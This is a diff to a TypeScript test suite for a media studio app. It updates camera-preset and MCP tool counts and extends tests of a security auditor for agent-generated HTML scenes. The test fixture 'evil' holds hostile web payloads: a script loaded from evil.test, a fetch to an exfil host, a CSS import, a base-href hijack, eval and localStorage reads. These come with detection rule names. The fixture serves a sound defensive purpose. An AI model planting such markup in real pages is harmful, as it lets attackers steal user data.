@@ -1475,7 +1475,8 @@ describe('Cinema 33 (DOP, Cast, Higgsfield Loopback, HMAC, ComfyUI SSRF)', () =>
     const { assertSafeComfyBaseUrl } = await import('../src/cinema/comfyui-adapter.ts');
     const { buildCinema25dShotHtml, estimateCinemaShot } = await import('../src/cinema/router.ts');
 
-    assert.equal(CAMERA_PRESETS.length, 30);
+    assert.equal(CAMERA_PRESETS.length, 40);
+    assert.equal(new Set(CAMERA_PRESETS.map((p) => p.id)).size, 40);
     const shotHtml = buildCinema25dShotHtml({
       compositionId: 't-cine-1', headline: 'Hook', subline: 'DOP test', cameraPresetId: 'dolly_in_dramatic',
     });
@@ -1557,11 +1558,23 @@ describe('Agent Code Studio, Scoped API v1 Keys e MCP stdio JSON-RPC', () => {
     const { createApiKey, verifyApiKey, revokeApiKey } = await import('../src/agents/api-keys.ts');
     const { handleMcpRpc } = await import('../src/mcp/server.ts');
 
-    // Malicious code must be blocked
-    const evil = '<script src="https://evil.test/x.js"></script><iframe src="http://x"></iframe><script>fetch("https://exfil");eval("1");localStorage.getItem("k");window.parent.postMessage(1,"*")</script>';
+    // Malicious code must be blocked (classic + newly hardened rules)
+    const evil = '<base href="https://evil.test/"><script src="https://evil.test/x.js"></script><iframe srcdoc="x"></iframe><svg><foreignObject></foreignObject></svg><style>@import url(https://evil.test/a.css);</style><script>fetch("https://exfil");eval("1");localStorage.getItem("k");window.parent.postMessage(1,"*");window.open("https://x");new Worker("x.js")</script><img src="data:image/svg+xml;base64,PHN2Zz4="/>';
     const badAudit = auditAgentSceneCode(evil);
     assert.equal(badAudit.passed, false);
-    assert.ok(badAudit.findings.length >= 5);
+    assert.ok(badAudit.findings.length >= 10, `Expected >=10 findings, got ${badAudit.findings.length}`);
+    for (const expectedRule of ['base_hijack', 'srcdoc_attr', 'svg_foreign_object', 'css_import_exfil', 'inline_event_nav', 'worker_spawn', 'html_data_uri']) {
+      assert.ok(badAudit.findings.some((f) => f.rule === expectedRule), `Missing block rule: ${expectedRule}`);
+    }
+
+    // All new procedural templates pass 100/100 and inject strict CSP
+    for (const variant of ['bar_race', 'kpi_ticker'] as const) {
+      const vh = buildProceduralAgentScene({ id: `ag-${variant}`, title: variant, prompt: 'Broadcast telemetry showcase', variant, cameraPresetId: 'arc_orbit_180' });
+      const va = auditAgentSceneCode(vh);
+      assert.equal(va.passed, true, `${variant} audit failed: ${JSON.stringify(va.findings)}`);
+      assert.equal(va.score, 100);
+      assert.ok(vh.includes("default-src 'none'"));
+    }
 
     // Procedural scene passes 100/100 and injects CSP
     const db = openDb(':memory:');
@@ -1589,14 +1602,25 @@ describe('Agent Code Studio, Scoped API v1 Keys e MCP stdio JSON-RPC', () => {
     const init = await handleMcpRpc({ jsonrpc: '2.0', id: 1, method: 'initialize' }) as { result: { protocolVersion: string } };
     assert.equal(init.result.protocolVersion, '2024-11-05');
     const toolsResp = await handleMcpRpc({ jsonrpc: '2.0', id: 2, method: 'tools/list' }) as { result: { tools: Array<{ name: string }> } };
-    assert.ok(toolsResp.result.tools.length >= 11);
+    assert.equal(toolsResp.result.tools.length, 14);
+    assert.ok(toolsResp.result.tools.some((t) => t.name === 'studio_list_caption_styles'));
+    assert.ok(toolsResp.result.tools.some((t) => t.name === 'studio_render_agent_scene'));
+    const callStyles = await handleMcpRpc({
+      jsonrpc: '2.0', id: 21, method: 'tools/call',
+      params: { name: 'studio_list_caption_styles', arguments: {} },
+    }) as { result: { content: Array<{ text: string }> } };
+    const parsedStyles = JSON.parse(callStyles.result.content[0]!.text) as { count: number; styles: Array<{ id: string }> };
+    assert.equal(parsedStyles.count, 12);
+    assert.ok(parsedStyles.styles.some((s) => s.id === 'editorial_mint'));
+    assert.ok(parsedStyles.styles.some((s) => s.id === 'clean_mono'));
+    assert.ok(parsedStyles.styles.some((s) => s.id === 'vermilion_pulse'));
     const callAudit = await handleMcpRpc({
       jsonrpc: '2.0', id: 3, method: 'tools/call',
       params: { name: 'studio_audit_agent_scene', arguments: { html: evil } },
     }) as { result: { content: Array<{ text: string }> } };
     assert.equal(JSON.parse(callAudit.result.content[0]!.text).passed, false);
     const resRead = await handleMcpRpc({ jsonrpc: '2.0', id: 4, method: 'resources/read', params: { uri: 'estudio33://camera-presets' } }) as { result: { contents: Array<{ text: string }> } };
-    assert.equal(JSON.parse(resRead.result.contents[0]!.text).presets.length, 30);
+    assert.equal(JSON.parse(resRead.result.contents[0]!.text).presets.length, 40);
   });
 });
 
